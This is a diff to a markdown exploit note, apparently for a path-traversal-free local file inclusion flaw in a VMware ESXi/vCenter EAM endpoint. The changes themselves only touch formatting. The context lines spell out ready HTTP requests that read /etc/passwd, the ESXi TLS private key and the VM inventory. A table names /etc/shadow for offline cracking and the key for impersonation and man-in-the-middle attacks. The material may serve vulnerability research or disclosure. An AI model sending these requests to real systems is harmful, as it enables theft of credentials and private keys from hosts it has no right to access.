@@ -37,18 +37,21 @@ No traversal sequences (`../`) needed — endpoint maps param value directly to 
 ## Requests
 
 **Confirm LFI:**
+
 ```http
 GET /eam/vib?id=/etc/passwd HTTP/1.1
 Host: target.example.com
 ```
 
 **Extract TLS private key:**
+
 ```http
 GET /eam/vib?id=/etc/vmware/ssl/rui.key HTTP/1.1
 Host: target.example.com
 ```
 
 **Retrieve VM inventory:**
+
 ```http
 GET /eam/vib?id=/etc/vmware/hostd/vmInventory.xml HTTP/1.1
 Host: target.example.com
@@ -59,7 +62,7 @@ Host: target.example.com
 ## Target Files
 
 | Path | Contents | Impact |
-|------|----------|--------|
+| ------ | ---------- | -------- |
 | `/etc/passwd` | User list | Confirms LFI |
 | `/etc/shadow` | Password hashes | Offline cracking |
 | `/etc/vmware/ssl/rui.key` | ESXi TLS private key | Impersonate mgmt UI; MITM TLS |
